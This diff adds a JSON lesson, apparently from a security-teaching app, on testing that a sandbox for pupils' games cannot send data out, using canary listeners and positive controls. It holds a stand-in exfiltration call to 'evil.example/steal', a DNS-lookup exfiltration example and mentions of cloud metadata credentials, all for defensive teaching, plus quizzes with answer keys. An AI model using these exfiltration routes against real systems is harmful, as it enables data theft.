@@ -1,0 +1,502 @@
+{
+  "schemaVersion": 1,
+  "id": "nobody-phones-home",
+  "kind": "lesson",
+  "title": "Nobody Phones Home",
+  "goal": "You'll be able to test that code in a sandbox can't send data out, and trust the result.",
+  "minutes": 5,
+  "steps": [
+    {
+      "id": "reserved-name",
+      "type": "spot",
+      "language": "typescript",
+      "code": [
+        "test(\"games can't phone home\", async () => {",
+        "  const game = await publish(`",
+        "    try {",
+        "      await fetch(\"https://evil.example/steal\");",
+        "      report(\"sent\");",
+        "    } catch { report(\"blocked\"); }",
+        "  `);",
+        "  expect(await run(game)).toBe(\"blocked\");",
+        "});"
+      ],
+      "targets": [
+        4
+      ],
+      "explanation": "Names ending in `.example` are reserved for documentation and lead nowhere, so this fails from any computer on earth. \"Blocked\" and \"doesn't exist\" look the same from inside. The target has to be one that **would** answer.",
+      "prompt": "Tinkerbox lets pupils publish small games that run in a sandbox. This test says the sandbox can't call out. It would pass with **no sandbox at all**. Tap the line to blame."
+    },
+    {
+      "id": "canary-listener",
+      "type": "concept",
+      "visual": {
+        "kind": "flow",
+        "nodes": [
+          {
+            "id": "n0",
+            "label": "Game in sandbox",
+            "icon": "🎮"
+          },
+          {
+            "id": "n1",
+            "label": "Outbound rule",
+            "icon": "🧱"
+          },
+          {
+            "id": "n2",
+            "label": "Your listener",
+            "icon": "📡"
+          }
+        ],
+        "edges": [
+          {
+            "from": "n0",
+            "to": "n1",
+            "label": "token g-17"
+          },
+          {
+            "from": "n1",
+            "to": "n2",
+            "label": "anything?"
+          }
+        ]
+      },
+      "title": "Listen from the other side",
+      "body": "Run a small server of your own, outside the sandbox: a **canary listener**. Give every attempt its own token. The code inside tries to reach it, and you read the **listener's log**. Don't ask the prisoner whether he escaped. Look outside."
+    },
+    {
+      "id": "positive-twin",
+      "type": "choice",
+      "explanation": "That's the **positive control**: same code, same address, no sandbox, and it must arrive. In week two the listener's certificate had expired. Nothing could have reached it, and every test was green.",
+      "prompt": "Tinkerbox's listener has heard nothing from the sandbox for weeks. What makes that silence mean something?",
+      "options": [
+        {
+          "id": "a",
+          "text": "A report from inside saying that each try was blocked",
+          "correct": false,
+          "feedback": "It would say the same if the listener's address had a typo."
+        },
+        {
+          "id": "b",
+          "text": "A longer wait, in case the message is slow",
+          "correct": false,
+          "feedback": "Four weeks is a patient postman. That isn't the missing part."
+        },
+        {
+          "id": "c",
+          "text": "A second listener, hosted in another country",
+          "correct": false,
+          "feedback": "Two silent phones. You still don't know if either is plugged in."
+        },
+        {
+          "id": "d",
+          "text": "A call from outside the sandbox arrives in the log",
+          "correct": true
+        }
+      ]
+    },
+    {
+      "id": "ways-out",
+      "type": "multi",
+      "explanation": "Data can hide in a **name lookup**, ride on a redirect, or leave from the player's browser, where your server's rules don't apply. Each needs its own test. The loop is a different problem: it annoys, but it tells nobody anything.",
+      "prompt": "Tinkerbox now blocks games from calling unknown addresses. Which of these could still carry data out?",
+      "options": [
+        {
+          "id": "a",
+          "text": "A picture that the player's browser loads",
+          "correct": true
+        },
+        {
+          "id": "b",
+          "text": "A loop that uses up its processor time",
+          "correct": false
+        },
+        {
+          "id": "c",
+          "text": "An allowed site that redirects to another one",
+          "correct": true
+        },
+        {
+          "id": "d",
+          "text": "Looking up a name such as `ana-7b.attacker.test`",
+          "correct": true
+        },
+        {
+          "id": "e",
+          "text": "Reading the game's own saved scores",
+          "correct": false
+        }
+      ]
+    },
+    {
+      "id": "check-every-hop",
+      "type": "simulate",
+      "intro": "Your canary listener waits outside. The allowed site has an open redirect.",
+      "controls": [
+        {
+          "id": "rule",
+          "label": "The outbound rule",
+          "options": [
+            {
+              "id": "first",
+              "label": "Checks the first address"
+            },
+            {
+              "id": "hop",
+              "label": "Checks every hop, and does the name lookups itself"
+            }
+          ]
+        },
+        {
+          "id": "way",
+          "label": "The game tries",
+          "options": [
+            {
+              "id": "direct",
+              "label": "The listener, directly"
+            },
+            {
+              "id": "redirect",
+              "label": "The allowed site, which redirects"
+            },
+            {
+              "id": "dns",
+              "label": "A lookup with data in the name"
+            }
+          ]
+        }
+      ],
+      "outcomes": [
+        {
+          "when": {
+            "rule": "first",
+            "way": "direct"
+          },
+          "output": "Listener: silent. Blocked, as promised.\nThis is the only one most teams test.",
+          "success": false,
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "n0",
+                "label": "Game",
+                "icon": "🎮"
+              },
+              {
+                "id": "n1",
+                "label": "Rule",
+                "icon": "🧱"
+              },
+              {
+                "id": "n2",
+                "label": "Listener",
+                "icon": "📡"
+              }
+            ],
+            "edges": [
+              {
+                "from": "n0",
+                "to": "n1",
+                "label": "direct"
+              },
+              {
+                "from": "n1",
+                "to": "n0",
+                "label": "no",
+                "tone": "good"
+              }
+            ]
+          }
+        },
+        {
+          "when": {
+            "rule": "first",
+            "way": "redirect"
+          },
+          "output": "Listener: 1 request, token g-17.\nThe first address was fine. Nobody looked at the second.",
+          "success": false,
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "n0",
+                "label": "Game",
+                "icon": "🎮"
+              },
+              {
+                "id": "n1",
+                "label": "Rule",
+                "icon": "🧱"
+              },
+              {
+                "id": "n2",
+                "label": "Allowed site",
+                "icon": "🏫"
+              },
+              {
+                "id": "n3",
+                "label": "Listener",
+                "icon": "📡"
+              }
+            ],
+            "edges": [
+              {
+                "from": "n0",
+                "to": "n1"
+              },
+              {
+                "from": "n1",
+                "to": "n2",
+                "label": "fine"
+              },
+              {
+                "from": "n2",
+                "to": "n3",
+                "label": "redirect",
+                "tone": "bad",
+                "animated": true
+              }
+            ]
+          }
+        },
+        {
+          "when": {
+            "rule": "first",
+            "way": "dns"
+          },
+          "output": "Listener: 1 lookup for \"ana-7b\".\nNo connection was made. The question was the message.",
+          "success": false,
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "n0",
+                "label": "Game",
+                "icon": "🎮"
+              },
+              {
+                "id": "n1",
+                "label": "Name lookup",
+                "icon": "📖"
+              },
+              {
+                "id": "n2",
+                "label": "Listener",
+                "icon": "📡"
+              }
+            ],
+            "edges": [
+              {
+                "from": "n0",
+                "to": "n1",
+                "label": "ana-7b?"
+              },
+              {
+                "from": "n1",
+                "to": "n2",
+                "label": "passed on",
+                "tone": "bad",
+                "animated": true
+              }
+            ]
+          }
+        },
+        {
+          "when": {
+            "rule": "hop",
+            "way": "direct"
+          },
+          "output": "Listener: silent.\nGood, but the weaker rule passes this one too.",
+          "success": false,
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "n0",
+                "label": "Game",
+                "icon": "🎮"
+              },
+              {
+                "id": "n1",
+                "label": "Rule",
+                "icon": "🧱"
+              },
+              {
+                "id": "n2",
+                "label": "Listener",
+                "icon": "📡"
+              }
+            ],
+            "edges": [
+              {
+                "from": "n0",
+                "to": "n1",
+                "label": "direct"
+              },
+              {
+                "from": "n1",
+                "to": "n0",
+                "label": "no",
+                "tone": "good"
+              }
+            ]
+          }
+        },
+        {
+          "when": {
+            "rule": "hop",
+            "way": "redirect"
+          },
+          "output": "Listener: silent. The second hop was checked and stopped.",
+          "success": true,
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "n0",
+                "label": "Game",
+                "icon": "🎮"
+              },
+              {
+                "id": "n1",
+                "label": "Allowed site",
+                "icon": "🏫"
+              },
+              {
+                "id": "n2",
+                "label": "Rule",
+                "icon": "🧱"
+              },
+              {
+                "id": "n3",
+                "label": "Listener",
+                "icon": "📡"
+              }
+            ],
+            "edges": [
+              {
+                "from": "n0",
+                "to": "n1"
+              },
+              {
+                "from": "n1",
+                "to": "n2",
+                "label": "redirect"
+              },
+              {
+                "from": "n2",
+                "to": "n0",
+                "label": "no",
+                "tone": "good"
+              }
+            ]
+          }
+        },
+        {
+          "when": {
+            "rule": "hop",
+            "way": "dns"
+          },
+          "output": "Listener: silent. The proxy looks up allowed names only.",
+          "success": true,
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "n0",
+                "label": "Game",
+                "icon": "🎮"
+              },
+              {
+                "id": "n1",
+                "label": "Rule",
+                "icon": "🧱"
+              },
+              {
+                "id": "n2",
+                "label": "Listener",
+                "icon": "📡"
+              }
+            ],
+            "edges": [
+              {
+                "from": "n0",
+                "to": "n1",
+                "label": "ana-7b?"
+              },
+              {
+                "from": "n1",
+                "to": "n0",
+                "label": "not on the list",
+                "tone": "good"
+              }
+            ]
+          }
+        }
+      ],
+      "explanation": "The direct try passes with both rules, so it can't tell them apart. **Redirects** and **name lookups** do. A test that every design passes, the bad one included, isn't telling you anything.",
+      "prompt": "Games may fetch from `cdn.school.test` only. Find a rule and a try that together show that the stronger rule is better than the weaker one."
+    },
+    {
+      "id": "inside-targets",
+      "type": "match",
+      "explanation": "`169.254.169.254` is the famous one: on many clouds, a server can ask that address who it is and get keys to prove it. Test each from inside the sandbox, against harmless listeners of your own. You want proof of \"no\", and no real keys in the log.",
+      "prompt": "Out isn't the only direction. Match each address a Tinkerbox game might try from **your** servers to what's there.",
+      "pairs": [
+        {
+          "id": "a",
+          "left": "`169.254.169.254`",
+          "right": "Cloud metadata, often with credentials"
+        },
+        {
+          "id": "b",
+          "left": "`localhost`",
+          "right": "Other programs on the same machine"
+        },
+        {
+          "id": "c",
+          "left": "`10.0.0.12`",
+          "right": "A machine on your private network"
+        },
+        {
+          "id": "d",
+          "left": "`cdn.school.test`",
+          "right": "The one place games may go"
+        }
+      ]
+    },
+    {
+      "id": "policy-applied",
+      "type": "choice",
+      "explanation": "Kubernetes **stores** the policy. The network plugin enforces it, and some don't. No error, no warning. That's why you test the effect and not the setting: the file said no, and the packet left.",
+      "prompt": "Tinkerbox runs on Kubernetes. A NetworkPolicy blocks all outgoing traffic. `kubectl` lists it, and its namespace and labels are right. The canary listener gets a request anyway. What's the likely cause?",
+      "options": [
+        {
+          "id": "a",
+          "text": "The policy needs a day before it reaches every machine",
+          "correct": false,
+          "feedback": "Policies are applied in moments, by whatever enforces them. If something does."
+        },
+        {
+          "id": "b",
+          "text": "A second policy allows this traffic, and the two add up",
+          "correct": false,
+          "feedback": "They do add up, so this is a sharp guess. But the prompt mentions one policy, and one is all there is."
+        },
+        {
+          "id": "c",
+          "text": "The listener is on a list of trusted addresses",
+          "correct": false,
+          "feedback": "Policies have no hidden guest list."
+        },
+        {
+          "id": "d",
+          "text": "The cluster's network plugin doesn't enforce policies",
+          "correct": true
+        }
+      ]
+    }
+  ],
+  "takeaway": "For every \"it can't get out\" test, keep a twin that must get out. If the twin fails as well, your test is unplugged."
+}
